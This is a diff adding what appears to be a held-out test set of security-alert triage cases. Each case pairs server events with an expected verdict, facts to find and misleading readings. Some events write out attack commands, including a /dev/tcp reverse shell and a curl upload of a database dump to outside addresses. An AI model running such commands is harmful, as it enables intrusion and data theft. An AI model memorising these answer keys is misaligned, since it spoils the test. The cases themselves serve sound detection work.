@@ -1,0 +1,668 @@
+# Cases for the next score. Closed until then: the README says who may read them.
+
+checked_by = "not checked yet"
+
+[[case]]
+id = "n01"
+kind = "new-service"
+machine = "files-02"
+begins = 2026-12-01T11:30:00Z
+verdict = "needs a person"
+reason = "The service belongs to software that a known administrator installed, but it is a tool to control a computer from far away, on the server with customer documents. No alert shows whether that was agreed."
+start = "service"
+start_rule = "554"
+events = [
+  { at = 0, do = "sign-in", account = "tomas", from = "10.20.30.51", lasts = 400, label = "login" },
+  { at = 65, do = "command", account = "tomas", command = "/usr/bin/apt-get install rustdesk", lasts = 18, label = "order" },
+  { at = 74, do = "software", action = "install", package = "rustdesk", version = "1.3.2", lasts = 4, label = "package" },
+  { at = 75, do = "file", path = "/etc/systemd/system/rustdesk.service", action = "add", text = "[Service]\nExecStart=/usr/bin/rustdesk --service\n", label = "service" },
+]
+must_find = [
+  { fact = "rustdesk was installed at the same moment, and the service has its name", labels = ["order", "package", "service"] },
+  { fact = "rustdesk gives control of the machine from far away, and files-02 holds customer documents", labels = ["package"] },
+  { fact = "tomas is an administrator and came from the usual workstation at a usual hour", labels = ["login"] },
+]
+nothing_found = ["no failed logins for tomas", "no sign-in from an outside address"]
+misleading = ["noise because a known administrator installed the package", "real because attackers use such tools too"]
+
+[[case]]
+id = "n02"
+kind = "failed-logins"
+machine = "build-01"
+begins = 2026-12-02T08:31:00Z
+verdict = "noise"
+reason = "Tomas mistyped the own account name once and signed in from the same workstation a few seconds later."
+start = "typo"
+start_rule = "5710"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "tomsa", from = "10.20.30.51", count = 1, exists = false, label = "typo" },
+  { at = 14, do = "sign-in", account = "tomas", from = "10.20.30.51", lasts = 900, label = "login" },
+  { at = 50, do = "command", account = "tomas", command = "/usr/bin/df -h" },
+]
+must_find = [
+  { fact = "there was one attempt, and the name tomsa is tomas with two letters swapped", labels = ["typo"] },
+  { fact = "the source is the workstation of tomas, who signed in from it 14 seconds later", labels = ["login"] },
+]
+nothing_found = ["no attempts on other names from ws-tomas"]
+misleading = ["needs a person because the account does not exist"]
+
+[[case]]
+id = "n03"
+kind = "changed-file"
+machine = "db-01"
+begins = 2026-12-03T01:20:00Z
+verdict = "real"
+reason = "The machine now takes software from an unknown outside address without checking who made it. Nobody was at work on the machine, and the asset list says nothing about updates by itself."
+start = "change"
+start_rule = "550"
+files = [
+  { path = "/etc/apt/sources.list", text = "deb http://archive.ubuntu.com/ubuntu noble main restricted universe\ndeb http://security.ubuntu.com/ubuntu noble-security main\n" },
+]
+events = [
+  { at = 0, do = "sign-in", account = "ines", from = "10.20.30.52", lasts = 90 },
+  { at = 7500, do = "file", path = "/etc/apt/sources.list", action = "append", text = "deb [trusted=yes] http://203.0.113.77/ubuntu noble main\n", label = "change" },
+]
+must_find = [
+  { fact = "the diff adds an outside address as a source of software", labels = ["change"] },
+  { fact = "trusted=yes switches off the check of the signature", labels = ["change"] },
+]
+nothing_found = ["no sign-in or administrator command near the change", "no software installed or updated at that time"]
+misleading = ["ines did it: that session ended two hours before and ran no command", "noise because software sources change during updates"]
+
+[[case]]
+id = "n04"
+kind = "normal-activity"
+machine = "mail-01"
+begins = 2026-12-04T03:22:00Z
+verdict = "noise"
+reason = "The administrator on call at night restarted the mail service from the usual laptop. That is ordinary work."
+start = "restart"
+start_rule = "5402"
+events = [
+  { at = 0, do = "sign-in", account = "ines", from = "10.20.30.52", method = "publickey", lasts = 840, label = "login" },
+  { at = 75, do = "command", account = "ines", command = "/usr/bin/journalctl -u postfix -n 100", label = "look" },
+  { at = 290, do = "command", account = "ines", command = "/usr/bin/systemctl restart postfix", lasts = 2, label = "restart" },
+]
+must_find = [
+  { fact = "the command restarts the mail service on the mail server", labels = ["restart"] },
+  { fact = "ines is an administrator, is on call at night and came from the usual laptop", labels = ["login"] },
+  { fact = "ines read the log of the same service first", labels = ["look"] },
+]
+nothing_found = ["no failed logins for ines", "no changed file, new account or new software"]
+misleading = ["needs a person because of the hour: ines is on call at night"]
+
+[[case]]
+id = "n05"
+kind = "failed-then-success"
+machine = "files-02"
+begins = 2026-12-07T12:24:00Z
+verdict = "real"
+reason = "Someone on the workstation of priya guessed the password of the administrator tomas and read the file with the stored passwords of all accounts."
+start = "login"
+start_rule = "40112"
+events = [
+  { at = 0, do = "sign-in", account = "priya", from = "10.20.30.53", lasts = 1500 },
+  { at = 640, do = "failed-sign-ins", account = "tomas", from = "10.20.30.53", count = 14, every = 0.6, label = "tries" },
+  { at = 652, do = "sign-in", account = "tomas", from = "10.20.30.53", lasts = 130, label = "login" },
+  { at = 690, do = "command", account = "tomas", command = "/usr/bin/cat /etc/shadow", label = "read" },
+]
+must_find = [
+  { fact = "14 wrong passwords in about eight seconds, which is the speed of a program", labels = ["tries"] },
+  { fact = "the source is ws-priya, and tomas signs in from ws-tomas", labels = ["login"] },
+  { fact = "the next command shows the stored passwords of all accounts", labels = ["read"] },
+]
+nothing_found = ["no earlier sign-in of tomas from ws-priya"]
+misleading = ["noise because the address is ours and the hour is usual", "priya forgot a password: the account is that of tomas"]
+
+[[case]]
+id = "n06"
+kind = "new-user"
+machine = "files-02"
+begins = 2026-12-14T08:12:00Z
+verdict = "noise"
+reason = "The asset list says that yara starts on this day as a user of files-02. A known administrator made the account from the usual workstation."
+start = "account"
+start_rule = "5902"
+events = [
+  { at = 0, do = "sign-in", account = "tomas", from = "10.20.30.51", lasts = 420, label = "login" },
+  { at = 95, do = "command", account = "tomas", command = "/usr/sbin/useradd --create-home --shell /bin/bash yara", lasts = 1, label = "order" },
+  { at = 95.1, do = "new-account", name = "yara", uid = 1006, gid = 1006, home = "/home/yara", shell = "/bin/bash", label = "account" },
+]
+must_find = [
+  { fact = "yara is in the asset list as a user of files-02 from 14 December 2026, the day of the alert", labels = ["account"] },
+  { fact = "tomas gave the command and came from the usual workstation", labels = ["login", "order"] },
+]
+nothing_found = ["yara was not added to an administrator group"]
+misleading = ["needs a person because an account for a person with a shell was made by hand"]
+
+[[case]]
+id = "n07"
+kind = "new-service"
+machine = "web-01"
+begins = 2026-12-08T15:10:00Z
+verdict = "real"
+reason = "svc-deploy signed in from outside with a password and wrote a service as administrator. It works only from build-01, only with a key and without administrator rights."
+start = "service"
+start_rule = "554"
+new_administrators = ["svc-deploy"]
+events = [
+  { at = 0, do = "sign-in", account = "svc-deploy", from = "10.20.30.13", method = "publickey", lasts = 25, label = "usual" },
+  { at = 3300, do = "sign-in", account = "svc-deploy", from = "192.0.2.140", lasts = 260, label = "login" },
+  { at = 3372, do = "command", account = "svc-deploy", command = "/usr/bin/tee /etc/systemd/system/web-cache-sync.service", label = "order" },
+  { at = 3372.4, do = "file", path = "/etc/systemd/system/web-cache-sync.service", action = "add", text = "[Service]\nExecStart=/var/www/.cache/sync\n", label = "service" },
+]
+must_find = [
+  { fact = "svc-deploy came from an outside address, and the asset list allows only build-01", labels = ["login"] },
+  { fact = "svc-deploy used administrator rights that it should not have", labels = ["order"] },
+  { fact = "the usual sign-in, 55 minutes earlier, came from build-01 with a key", labels = ["usual"] },
+]
+nothing_found = ["no failed logins for svc-deploy, so the password was known", "no software installed at that time"]
+misleading = ["noise because svc-deploy puts new versions on this machine"]
+
+[[case]]
+id = "n08"
+kind = "failed-logins"
+machine = "db-01"
+begins = 2026-12-09T13:42:00Z
+verdict = "needs a person"
+reason = "Three slow mistakes with the account of an outside technician. Whether rafael was expected on this day was agreed by telephone, so only ines knows."
+start = "tries"
+start_rule = "5760"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "rafael", from = "203.0.113.118", count = 3, every = 14, uneven = true, label = "tries" },
+]
+must_find = [
+  { fact = "three attempts at the speed of a person, from one outside address", labels = ["tries"] },
+  { fact = "rafael works from outside, but only on days agreed with ines", labels = ["tries"] },
+]
+nothing_found = ["no sign-in of rafael, so the usual address is not known", "no other account tried from this address"]
+misleading = ["real because the address is outside: rafael always comes from outside", "noise because there were only three attempts"]
+
+[[case]]
+id = "n09"
+kind = "changed-file"
+machine = "db-01"
+begins = 2026-12-10T09:48:00Z
+verdict = "noise"
+reason = "The administrator of the database keeps the last 30 log files and no longer only 10. The diff shows nothing else, and everything about the sign-in is usual."
+start = "change"
+start_rule = "550"
+files = [
+  { path = "/etc/logrotate.d/postgresql-common", text = "/var/log/postgresql/*.log {\n       weekly\n       rotate 10\n       copytruncate\n       compress\n       notifempty\n       missingok\n}\n" },
+]
+events = [
+  { at = 0, do = "sign-in", account = "mei", from = "10.20.30.55", lasts = 500, label = "login" },
+  { at = 120, do = "command", account = "mei", command = "/usr/bin/nano /etc/logrotate.d/postgresql-common", lasts = 60, label = "order" },
+  { at = 168, do = "file", path = "/etc/logrotate.d/postgresql-common", action = "replace", old = "rotate 10", new = "rotate 30", label = "change" },
+]
+must_find = [
+  { fact = "the diff changes only the number of old logs that are kept, from 10 to 30", labels = ["change"] },
+  { fact = "mei opened this file less than a minute before", labels = ["order"] },
+  { fact = "mei is the administrator of db-01 and came from the usual workstation at a usual hour", labels = ["login"] },
+]
+nothing_found = ["no failed logins for mei"]
+misleading = ["real because the change is about logs: more of them are kept"]
+
+[[case]]
+id = "n10"
+kind = "normal-activity"
+machine = "db-01"
+begins = 2026-12-11T02:36:00Z
+verdict = "real"
+reason = "The files of the customer database were packed and sent to an outside address at night, long after the hours of mei."
+start = "pack"
+start_rule = "5402"
+events = [
+  { at = 0, do = "sign-in", account = "mei", from = "10.20.30.55", lasts = 900, label = "login" },
+  { at = 40, do = "command", account = "mei", command = "/usr/bin/tar -czf /tmp/pg.tgz /var/lib/postgresql/16/main", lasts = 210, label = "pack" },
+  { at = 300, do = "command", account = "mei", command = "/usr/bin/curl -T /tmp/pg.tgz http://203.0.113.90/in/", lasts = 320, label = "send" },
+]
+must_find = [
+  { fact = "the command packs all files of the customer database", labels = ["pack"] },
+  { fact = "four minutes later the packed file was sent to an outside address", labels = ["send"] },
+  { fact = "mei works from 08:00 to 17:00, and this was after 02:30", labels = ["login"] },
+]
+nothing_found = ["no failed logins for mei", "no earlier copy of this kind"]
+misleading = ["noise because mei looks after the database and came from the usual workstation", "a backup: backup-01 makes those, and it copies files-02 and mail-01"]
+
+[[case]]
+id = "n11"
+kind = "failed-then-success"
+machine = "web-01"
+begins = 2026-12-14T09:03:00Z
+verdict = "noise"
+reason = "Omar mistyped the password twice at the own workstation in the morning, and then did ordinary work on the website."
+start = "login"
+start_rule = "5715"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "omar", from = "10.20.30.56", count = 2, every = 7, uneven = true, label = "tries" },
+  { at = 19, do = "sign-in", account = "omar", from = "10.20.30.56", lasts = 1300, label = "login" },
+  { at = 100, do = "command", account = "omar", command = "/usr/sbin/nginx -t", lasts = 0.1, label = "work" },
+]
+must_find = [
+  { fact = "only two wrong passwords, seconds apart, at the speed of a person", labels = ["tries"] },
+  { fact = "the source is the workstation of omar, who looks after web-01", labels = ["login"] },
+  { fact = "the command afterwards only tests the settings of the web server", labels = ["work"] },
+]
+nothing_found = ["no other account tried from ws-omar", "no changed file, new account or new software afterwards"]
+misleading = ["needs a person because a sign-in followed failures"]
+
+[[case]]
+id = "n12"
+kind = "new-user"
+machine = "build-01"
+begins = 2026-12-15T13:25:00Z
+verdict = "needs a person"
+reason = "The account comes with a package, but kofi installed it from a downloaded file, and the account can sign in. No alert shows where the file came from."
+start = "account"
+start_rule = "5902"
+events = [
+  { at = 0, do = "sign-in", account = "kofi", from = "10.20.30.54", lasts = 700, label = "login" },
+  { at = 210, do = "command", account = "kofi", command = "/usr/bin/dpkg -i /home/kofi/Downloads/pipeline-runner_3.4_amd64.deb", lasts = 6, label = "order" },
+  { at = 211, do = "software", action = "install", package = "pipeline-runner", version = "3.4", lasts = 3, label = "package" },
+  { at = 212, do = "new-account", name = "pipeline", uid = 1006, gid = 1006, home = "/var/lib/pipeline", shell = "/bin/bash", label = "account" },
+]
+must_find = [
+  { fact = "the package pipeline-runner was installed at the same moment", labels = ["package"] },
+  { fact = "it came from a file in the downloads of kofi and not from the usual software source", labels = ["order"] },
+  { fact = "the account has a shell, so it can be used to sign in", labels = ["account"] },
+  { fact = "kofi may run commands as administrator on build-01", labels = ["login"] },
+]
+nothing_found = ["the account was not added to an administrator group", "no sign-in with the new account"]
+misleading = ["noise because an administrator of this machine installed a package in the same seconds"]
+
+[[case]]
+id = "n13"
+kind = "changed-file"
+machine = "files-02"
+begins = 2026-12-16T22:05:00Z
+verdict = "real"
+reason = "Kofi may run commands as administrator on build-01 only, but used administrator rights on the file server and opened the customer documents to everyone in the network without a password."
+start = "change"
+start_rule = "550"
+new_administrators = ["kofi"]
+files = [
+  { path = "/etc/samba/smb.conf", text = "[global]\n   workgroup = OFFICE\n   map to guest = bad user\n\n[customers]\n   path = /srv/customers\n   valid users = @customers\n   read only = no\n" },
+]
+events = [
+  { at = 0, do = "sign-in", account = "kofi", from = "10.20.30.54", lasts = 410, label = "login" },
+  { at = 130, do = "command", account = "kofi", command = "/usr/bin/nano /etc/samba/smb.conf", lasts = 75, label = "order" },
+  { at = 196, do = "file", path = "/etc/samba/smb.conf", action = "replace", old = "   valid users = @customers\n", new = "   guest ok = yes\n", label = "change" },
+  { at = 240, do = "command", account = "kofi", command = "/usr/bin/systemctl restart smbd", lasts = 1, label = "restart" },
+]
+must_find = [
+  { fact = "the diff removes the list of allowed users and lets guests in without a password", labels = ["change"] },
+  { fact = "files-02 holds customer documents", labels = ["change"] },
+  { fact = "kofi did it, and has administrator rights on build-01 only", labels = ["login", "order"] },
+  { fact = "the restart put the change into use", labels = ["restart"] },
+]
+nothing_found = ["no failed logins for kofi", "no software installed or updated at that time"]
+misleading = ["noise because kofi is an administrator and came from the usual workstation: the rights are for another machine"]
+
+[[case]]
+id = "n14"
+kind = "failed-logins"
+machine = "web-01"
+begins = 2026-12-17T19:14:00Z
+verdict = "noise"
+reason = "A stranger from the internet tried common names that do not exist here, on the machine that is open to the internet. The asset list says that this happens all day, and nobody got in."
+start = "tries"
+start_rule = "5712"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "admin", from = "198.51.100.23", count = 5, every = 1.2, exists = false, label = "tries" },
+  { at = 7, do = "failed-sign-ins", account = "ubuntu", from = "198.51.100.23", count = 5, every = 1.2, exists = false, label = "tries" },
+  { at = 14, do = "failed-sign-ins", account = "oracle", from = "198.51.100.23", count = 5, every = 1.2, exists = false, label = "tries" },
+]
+must_find = [
+  { fact = "only names that do not exist were tried", labels = ["tries"] },
+  { fact = "web-01 is open to the internet, and the asset list expects such attempts", labels = ["tries"] },
+]
+nothing_found = ["no sign-in from this address", "no attempt on a real account"]
+misleading = ["real because there were many fast attempts from outside"]
+
+[[case]]
+id = "n15"
+kind = "new-service"
+machine = "mail-01"
+begins = 2026-12-18T06:24:00Z
+verdict = "needs a person"
+reason = "The service appeared a few minutes after an update of the day, but the only package updated then holds tables of time zones and brings no service. Nothing shows who added it or what it runs."
+start = "service"
+start_rule = "554"
+events = [
+  { at = 0, do = "software", action = "upgrade", package = "tzdata", version = "2026c-0ubuntu0.24.04", old_version = "2026b-0ubuntu0.24.04", lasts = 3, label = "package" },
+  { at = 210, do = "file", path = "/etc/systemd/system/mail-relay-check.service", action = "add", text = "[Service]\nExecStart=/usr/local/bin/mail-relay-check\n", label = "service" },
+]
+must_find = [
+  { fact = "the only update at that time was tzdata, and the service does not belong to it", labels = ["package", "service"] },
+  { fact = "the alert does not show the content of the file", labels = ["service"] },
+]
+nothing_found = ["no package with the name of the service", "no sign-in or administrator command near it"]
+misleading = ["noise because mail-01 updates itself at this hour", "real because the author is unknown: nothing shows harm"]
+
+[[case]]
+id = "n16"
+kind = "failed-then-success"
+machine = "build-01"
+begins = 2026-12-19T19:32:00Z
+verdict = "real"
+reason = "A program on the shared computer in the meeting room tried four of our accounts one after another, until a password of kofi fitted."
+start = "login"
+start_rule = "40112"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "tomas", from = "10.20.30.70", count = 4, every = 0.8, label = "others" },
+  { at = 4, do = "failed-sign-ins", account = "ines", from = "10.20.30.70", count = 4, every = 0.8, label = "others" },
+  { at = 8, do = "failed-sign-ins", account = "priya", from = "10.20.30.70", count = 4, every = 0.8, label = "others" },
+  { at = 12, do = "failed-sign-ins", account = "kofi", from = "10.20.30.70", count = 3, every = 0.8, label = "tries" },
+  { at = 16, do = "sign-in", account = "kofi", from = "10.20.30.70", lasts = 340, label = "login" },
+]
+must_find = [
+  { fact = "the same computer tried tomas, ines and priya just before, each four times", labels = ["others"] },
+  { fact = "15 wrong passwords in about 15 seconds, which is the speed of a program", labels = ["others", "tries"] },
+  { fact = "the source is meeting-pc, a shared computer, and kofi signs in from ws-kofi", labels = ["login"] },
+]
+nothing_found = ["no administrator command or changed file afterwards"]
+misleading = ["noise because kofi had only three wrong passwords", "needs a person because kofi may have sat there: a person does not try four accounts in 15 seconds"]
+
+[[case]]
+id = "n17"
+kind = "normal-activity"
+machine = "files-02"
+begins = 2026-12-20T02:04:00Z
+verdict = "noise"
+reason = "The nightly copy: svc-backup came from backup-01 at the usual hour, to the two machines that are copied every night."
+start = "login"
+start_rule = "5715"
+events = [
+  { at = 0, do = "sign-in", account = "svc-backup", from = "10.20.30.20", method = "publickey", lasts = 1260, label = "login" },
+  { at = 1290, do = "sign-in", account = "svc-backup", from = "10.20.30.20", method = "publickey", lasts = 700, machine = "mail-01", label = "next" },
+]
+must_find = [
+  { fact = "svc-backup came from backup-01, its only usual source, between 02:00 and 03:00", labels = ["login"] },
+  { fact = "the same account went on to mail-01, the other machine that is copied every night", labels = ["next"] },
+]
+nothing_found = ["no failed logins for svc-backup", "no administrator command or changed file"]
+misleading = ["real because someone signed in to an important machine at night"]
+
+[[case]]
+id = "n18"
+kind = "new-user"
+machine = "files-02"
+begins = 2026-12-21T20:47:00Z
+verdict = "real"
+reason = "The account of priya has no administrator rights, but made a new account and then gave it administrator rights."
+start = "account"
+start_rule = "5902"
+new_administrators = ["priya"]
+events = [
+  { at = 0, do = "sign-in", account = "priya", from = "10.20.30.53", lasts = 480, label = "login" },
+  { at = 110, do = "command", account = "priya", command = "/usr/sbin/useradd -m -s /bin/bash printing", lasts = 1, label = "order" },
+  { at = 110.1, do = "new-account", name = "printing", uid = 1006, gid = 1006, home = "/home/printing", shell = "/bin/bash", label = "account" },
+  { at = 131, do = "command", account = "priya", command = "/usr/sbin/usermod -aG sudo printing", lasts = 1, label = "rights" },
+  { at = 131.2, do = "file", path = "/etc/group", action = "replace", old = "sudo:x:27:tomas,ines\n", new = "sudo:x:27:tomas,ines,printing\n", label = "group" },
+]
+must_find = [
+  { fact = "priya gave the command, and has no administrator rights", labels = ["order"] },
+  { fact = "the new account was put in the group of the administrators", labels = ["rights", "group"] },
+]
+nothing_found = ["no software installed at that time", "no failed logins for priya"]
+misleading = ["noise because priya came from the usual workstation", "a system account for printers: it has a home folder and a shell"]
+
+[[case]]
+id = "n19"
+kind = "failed-logins"
+machine = "files-02"
+begins = 2026-12-10T21:20:00Z
+verdict = "needs a person"
+reason = "Someone at the workstation of yara tried the name yara late in the evening, four days before yara starts. A colleague may have prepared the workstation, or somebody used an empty desk. No alert shows who sat there."
+start = "tries"
+start_rule = "5710"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "yara", from = "10.20.30.57", count = 5, every = 12, exists = false, uneven = true, label = "tries" },
+]
+must_find = [
+  { fact = "the account yara did not exist yet, and yara starts on 14 December 2026", labels = ["tries"] },
+  { fact = "the source is ws-yara after 21:00, and the speed is that of a person", labels = ["tries"] },
+]
+nothing_found = ["no sign-in from ws-yara", "no other account tried from there"]
+misleading = ["noise because yara is in the asset list with this workstation", "noise because only a name that does not exist was tried"]
+
+[[case]]
+id = "n20"
+kind = "changed-file"
+machine = "build-01"
+begins = 2026-12-23T10:41:00Z
+verdict = "noise"
+reason = "Kofi removed a package with all its settings, and the deleted file belongs to that package. Kofi is administrator of this machine."
+start = "change"
+start_rule = "553"
+files = [
+  { path = "/etc/memcached.conf", text = "-m 64\n-p 11211\n-l 127.0.0.1\n" },
+]
+events = [
+  { at = 0, do = "sign-in", account = "kofi", from = "10.20.30.54", lasts = 800, label = "login" },
+  { at = 260, do = "command", account = "kofi", command = "/usr/bin/apt-get purge memcached", lasts = 9, label = "order" },
+  { at = 264, do = "software", action = "remove", package = "memcached", version = "1.6.24-1build3", lasts = 2, label = "package" },
+  { at = 267, do = "file", path = "/etc/memcached.conf", action = "delete", label = "change" },
+]
+must_find = [
+  { fact = "the package memcached was removed in the same seconds, and the file is its settings", labels = ["order", "package", "change"] },
+  { fact = "kofi is administrator on build-01 and came from the usual workstation", labels = ["login"] },
+]
+nothing_found = ["no failed logins for kofi", "no other deleted file"]
+misleading = ["needs a person because a settings file disappeared"]
+
+[[case]]
+id = "n21"
+kind = "normal-activity"
+machine = "db-01"
+begins = 2026-12-24T10:20:00Z
+verdict = "needs a person"
+reason = "A known administrator switched off the start of the Wazuh agent, so after the next restart the machine sends no more events. That can be planned work or a way to hide, and no alert shows which."
+start = "off"
+start_rule = "5402"
+events = [
+  { at = 0, do = "sign-in", account = "tomas", from = "10.20.30.51", lasts = 600, label = "login" },
+  { at = 180, do = "command", account = "tomas", command = "/usr/bin/systemctl disable wazuh-agent", lasts = 1, label = "off" },
+]
+must_find = [
+  { fact = "the command stops the Wazuh agent from starting with the machine, so the alerts of db-01 would end", labels = ["off"] },
+  { fact = "tomas is an administrator and came from the usual workstation at a usual hour", labels = ["login"] },
+]
+nothing_found = ["no command that switches it on again", "no failed logins for tomas"]
+misleading = ["noise because tomas is an administrator", "real because of the command alone"]
+
+[[case]]
+id = "n22"
+kind = "new-service"
+machine = "db-01"
+begins = 2026-12-26T05:02:00Z
+verdict = "real"
+reason = "The service has a name like a part of the system, but starts a hidden program from a folder in memory, as root. Nobody was at work on the machine."
+start = "service"
+start_rule = "554"
+events = [
+  { at = 0, do = "file", path = "/etc/systemd/system/systemd-udev-helper.service", action = "add", text = "[Unit]\nDescription=Udev helper\n", label = "service" },
+  { at = 48, do = "file", path = "/etc/systemd/system/systemd-udev-helper.service", action = "append", text = "\n[Service]\nUser=root\nExecStart=/dev/shm/.udev/helper\nRestart=always\n", label = "content" },
+]
+must_find = [
+  { fact = "the later change shows that the service runs /dev/shm/.udev/helper as root", labels = ["content"] },
+  { fact = "the program is in a hidden folder in memory, where no real software is installed", labels = ["content"] },
+]
+nothing_found = ["no software installed at that time", "no sign-in or administrator command near it"]
+misleading = ["noise because the name looks like a part of systemd", "needs a person because the first alert does not show the content: the next one does"]
+
+[[case]]
+id = "n23"
+kind = "failed-then-success"
+machine = "files-02"
+begins = 2026-12-28T11:16:00Z
+verdict = "needs a person"
+reason = "The account for the nightly copy was typed by hand on backup-01 during the day. An administrator may have tested the copy, or someone uses backup-01 who should not. No alert shows who it was."
+start = "login"
+start_rule = "5715"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "svc-backup", from = "10.20.30.20", count = 3, every = 10, uneven = true, label = "tries" },
+  { at = 44, do = "sign-in", account = "svc-backup", from = "10.20.30.20", lasts = 95, label = "login" },
+]
+must_find = [
+  { fact = "the source is backup-01, the usual one, but the hour is not: the copies start at 02:00", labels = ["login"] },
+  { fact = "three wrong passwords at the speed of a person, and then the right one, which a nightly program does not type", labels = ["tries"] },
+]
+nothing_found = ["no administrator command or changed file afterwards", "no other account tried from backup-01"]
+misleading = ["noise because svc-backup came from its only usual source", "real because a sign-in followed failures"]
+
+[[case]]
+id = "n24"
+kind = "normal-activity"
+machine = "web-01"
+begins = 2026-12-29T14:33:00Z
+verdict = "real"
+reason = "The command gives an outside address full control of the machine. No ordinary work needs it, whoever typed it."
+start = "shell"
+start_rule = "5402"
+events = [
+  { at = 0, do = "sign-in", account = "omar", from = "10.20.30.56", lasts = 3000, label = "login" },
+  { at = 45, do = "command", account = "omar", command = "/usr/bin/systemctl status nginx", label = "before" },
+  { at = 400, do = "command", account = "omar", command = "/usr/bin/bash -c bash -i >& /dev/tcp/198.51.100.177/4444 0>&1", lasts = 1900, label = "shell" },
+]
+must_find = [
+  { fact = "the command connects a shell with administrator rights to an outside address", labels = ["shell"] },
+  { fact = "the connection stayed open for more than half an hour", labels = ["shell"] },
+]
+nothing_found = ["no failed logins for omar"]
+misleading = ["noise because omar is administrator of this machine and came from the usual workstation", "an ordinary command because the same rule answers to every command"]
+
+[[case]]
+id = "n25"
+kind = "new-user"
+machine = "files-02"
+begins = 2026-12-30T15:08:00Z
+verdict = "needs a person"
+reason = "A known administrator made an account for a person who is not in the asset list. No alert shows who felix is or who asked for it."
+start = "account"
+start_rule = "5902"
+events = [
+  { at = 0, do = "sign-in", account = "ines", from = "10.20.30.52", lasts = 350, label = "login" },
+  { at = 84, do = "command", account = "ines", command = "/usr/sbin/useradd -m -s /bin/bash felix", lasts = 1, label = "order" },
+  { at = 84.1, do = "new-account", name = "felix", uid = 1006, gid = 1006, home = "/home/felix", shell = "/bin/bash", label = "account" },
+]
+must_find = [
+  { fact = "ines gave the command and came from the usual laptop", labels = ["login", "order"] },
+  { fact = "felix is not in the asset list and can sign in", labels = ["account"] },
+]
+nothing_found = ["felix was not added to an administrator group", "no software installed at that time", "no sign-in of felix"]
+misleading = ["noise because ines is an administrator"]
+
+[[case]]
+id = "n26"
+kind = "failed-logins"
+machine = "web-01"
+begins = 2026-12-31T03:05:00Z
+verdict = "real"
+reason = "One outside address tried six of our real accounts, one password each and minutes apart, so that no alarm for many failures starts. Whoever does this has a list of our accounts."
+start = "last"
+start_rule = "5760"
+events = [
+  { at = 0, do = "failed-sign-ins", account = "ines", from = "192.0.2.33", label = "tries" },
+  { at = 360, do = "failed-sign-ins", account = "kofi", from = "192.0.2.33", label = "tries" },
+  { at = 715, do = "failed-sign-ins", account = "mei", from = "192.0.2.33", label = "tries" },
+  { at = 1080, do = "failed-sign-ins", account = "priya", from = "192.0.2.33", label = "tries" },
+  { at = 1442, do = "failed-sign-ins", account = "tomas", from = "192.0.2.33", label = "tries" },
+  { at = 1800, do = "failed-sign-ins", account = "omar", from = "192.0.2.33", label = "last" },
+]
+must_find = [
+  { fact = "the same outside address tried five other accounts in the half hour before", labels = ["tries"] },
+  { fact = "all six accounts are real", labels = ["tries", "last"] },
+]
+nothing_found = ["no sign-in from this address", "no attempt on a name that does not exist"]
+misleading = ["noise because omar had only one wrong password", "the strangers that the asset list expects on web-01: they try names that do not exist"]
+
+[[case]]
+id = "n27"
+kind = "changed-file"
+machine = "db-01"
+begins = 2026-12-16T11:07:00Z
+verdict = "needs a person"
+reason = "The administrator of the database gave the workstation of omar access to all databases with customer records. Omar looks after the website only, and no alert shows whether this was agreed."
+start = "change"
+start_rule = "550"
+files = [
+  { path = "/etc/postgresql/16/main/pg_hba.conf", text = "# TYPE  DATABASE  USER  ADDRESS  METHOD\nlocal   all       postgres                 peer\nhost    all       all       127.0.0.1/32   scram-sha-256\nhost    website   website   10.20.30.14/32 scram-sha-256\n" },
+]
+events = [
+  { at = 0, do = "sign-in", account = "mei", from = "10.20.30.55", lasts = 640, label = "login" },
+  { at = 150, do = "command", account = "mei", command = "/usr/bin/vim /etc/postgresql/16/main/pg_hba.conf", lasts = 90, label = "order" },
+  { at = 231, do = "file", path = "/etc/postgresql/16/main/pg_hba.conf", action = "append", text = "host    all       all       10.20.30.56/32 scram-sha-256\n", label = "change" },
+  { at = 260, do = "command", account = "mei", command = "/usr/bin/systemctl reload postgresql", lasts = 1, label = "reload" },
+]
+must_find = [
+  { fact = "the diff lets 10.20.30.56, the workstation of omar, reach all databases with any database account", labels = ["change"] },
+  { fact = "mei opened the file just before, from the usual workstation at a usual hour", labels = ["login", "order"] },
+  { fact = "db-01 holds the customer records, and omar works on web-01", labels = ["change"] },
+]
+nothing_found = ["no failed logins for mei", "no software installed at that time"]
+misleading = ["noise because mei looks after the database", "real because it opens the database: the address is ours and a password is still needed"]
+
+[[case]]
+id = "n28"
+kind = "new-service"
+machine = "mail-01"
+begins = 2026-12-17T06:19:00Z
+verdict = "noise"
+reason = "The daily update of mail-01 brought a new version of the spam filter, and the service was added in the same seconds and has its name."
+start = "service"
+start_rule = "554"
+events = [
+  { at = 0, do = "software", action = "upgrade", package = "rspamd", version = "3.10.2-1", old_version = "3.8.4-1", lasts = 3, label = "package" },
+  { at = 1.5, do = "file", path = "/etc/systemd/system/rspamd-stats.service", action = "add", text = "[Service]\nExecStart=/usr/bin/rspamd-stats\n", label = "service" },
+]
+must_find = [
+  { fact = "the package rspamd was updated in the same seconds, and the name of the service begins with it", labels = ["package", "service"] },
+  { fact = "mail-01 updates its software by itself every day at 06:00", labels = ["package"] },
+]
+nothing_found = ["no sign-in or administrator command at that time"]
+misleading = ["needs a person because nobody ordered the installation"]
+
+[[case]]
+id = "n29"
+kind = "new-user"
+machine = "build-01"
+begins = 2026-12-18T04:12:00Z
+verdict = "real"
+reason = "Someone signed in as kofi from an unknown outside address at night and made an account that is disguised as a part of the system, with a shell and a hidden home folder."
+start = "account"
+start_rule = "5902"
+events = [
+  { at = 0, do = "sign-in", account = "kofi", from = "192.0.2.88", lasts = 190, label = "login" },
+  { at = 58, do = "command", account = "kofi", command = "/usr/sbin/useradd -m -d /var/tmp/.sync -s /bin/bash systemd-sync", lasts = 1, label = "order" },
+  { at = 58.1, do = "new-account", name = "systemd-sync", uid = 1006, gid = 1006, home = "/var/tmp/.sync", shell = "/bin/bash", label = "account" },
+]
+must_find = [
+  { fact = "kofi signs in from ws-kofi, and this was an outside address", labels = ["login"] },
+  { fact = "the name looks like a part of the system, but the account has a shell and a hidden home folder", labels = ["order", "account"] },
+]
+nothing_found = ["no failed logins for kofi, so the password was known", "no software installed at that time"]
